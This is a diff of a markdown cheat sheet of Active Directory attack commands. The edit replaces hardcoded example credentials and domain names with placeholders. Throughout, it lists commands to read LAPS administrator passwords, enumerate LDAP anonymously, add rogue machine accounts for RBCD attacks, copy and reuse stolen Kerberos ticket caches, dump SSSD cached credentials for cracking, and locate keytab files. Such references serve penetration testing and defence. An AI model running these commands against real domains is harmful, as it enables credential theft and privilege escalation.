@@ -1,10 +1,10 @@
-# AD Misconfigurations & Linux in AD
+# AD Account & Configuration Misconfigurations
 
 ## Password Misconfigurations
 
 ```bash
 # Password Not Required (PASSWD_NOTREQD)
-nxc ldap <DC_IP> -u john -p Password123 --password-not-required
+nxc ldap <DC_IP> -u '<USERNAME>' -p '<PASSWORD>' --password-not-required
 ```
 
 ```powershell
@@ -23,15 +23,15 @@ Get-ADFineGrainedPasswordPolicySubject -Identity "WeakPolicy"
 
 ```bash
 # Read LAPS password
-nxc ldap <DC_IP> -u john -p Password123 -M laps
-nxc smb <DC_IP> -u john -p Password123 -M laps
-python3 laps.py -u john -p Password123 -d corp.local -l <DC_IP>
-bloodyAD -u john -p Password123 -d corp.local --host <DC_IP> get object "CN=TARGET-PC,OU=Workstations,DC=corp,DC=local" --attr ms-mcs-admpwd
+nxc ldap <DC_IP> -u '<USERNAME>' -p '<PASSWORD>' -M laps
+nxc smb <DC_IP> -u '<USERNAME>' -p '<PASSWORD>' -M laps
+python3 laps.py -u '<USERNAME>' -p '<PASSWORD>' -d '<DOMAIN>' -l <DC_IP>
+bloodyAD -u '<USERNAME>' -p '<PASSWORD>' -d '<DOMAIN>' --host <DC_IP> get object "CN=<TARGET_COMPUTER>,OU=Workstations,DC=<DOMAIN>,DC=<TLD>" --attr ms-mcs-admpwd
 ```
 
 ```powershell
 Get-DomainComputer | Where-Object {$_."ms-mcs-admpwd" -ne $null} | Select-Object Name,"ms-mcs-admpwd"
-Find-AdmPwdExtendedRights -Identity "OU=Workstations,DC=corp,DC=local"
+Find-AdmPwdExtendedRights -Identity "OU=Workstations,DC=<DOMAIN>,DC=<TLD>"
 ```
 
 ## Pre-Windows 2000 Compatible Access
@@ -39,7 +39,7 @@ Find-AdmPwdExtendedRights -Identity "OU=Workstations,DC=corp,DC=local"
 If `Everyone` or `ANONYMOUS LOGON` is a member, unauthenticated LDAP enumeration is possible:
 
 ```bash
-ldapsearch -x -H ldap://<DC_IP> -b "DC=corp,DC=local" "(objectClass=user)"
+ldapsearch -x -H ldap://<DC_IP> -b "DC=<DOMAIN>,DC=<TLD>" "(objectClass=user)"
 ```
 
 ```cmd
@@ -51,9 +51,9 @@ net group "Pre-Windows 2000 Compatible Access" /domain
 By default, any domain user can add up to 10 machine accounts (used in RBCD attacks):
 
 ```bash
-nxc ldap <DC_IP> -u john -p Password123 -M MAQ
-impacket-addcomputer corp.local/john:Password123 -computer-name "EVIL$" -computer-pass "Evil@123" -dc-ip <DC_IP>
-nxc smb <DC_IP> -u 'EVIL$' -p 'Evil@123'
+nxc ldap <DC_IP> -u '<USERNAME>' -p '<PASSWORD>' -M MAQ
+impacket-addcomputer '<DOMAIN>/<USERNAME>:<PASSWORD>' -computer-name '<FAKE_COMPUTER>$' -computer-pass '<PASSWORD>' -dc-ip <DC_IP>
+nxc smb <DC_IP> -u '<FAKE_COMPUTER>$' -p '<PASSWORD>'
 ```
 
 ## Linux/Unix in AD (SSSD, Winbind, Keytabs)
@@ -68,11 +68,11 @@ ls /tmp/krb5cc_*
 klist -c /tmp/krb5cc_1000
 cp /tmp/krb5cc_1000 /tmp/stolen.ccache
 export KRB5CCNAME=/tmp/stolen.ccache
-impacket-smbclient -k -no-pass corp.local/john@fileserver.corp.local
+impacket-smbclient -k -no-pass '<DOMAIN>/<USERNAME>@<TARGET_FQDN>'
 
 # SSSD cached credentials
 ls /var/lib/sss/db/
-python3 sssd2hashcat.py /var/lib/sss/db/cache_corp.local.ldb
+python3 sssd2hashcat.py /var/lib/sss/db/cache_<DOMAIN>.ldb
 
 # Keytab files
 find / -name "*.keytab" 2>/dev/null
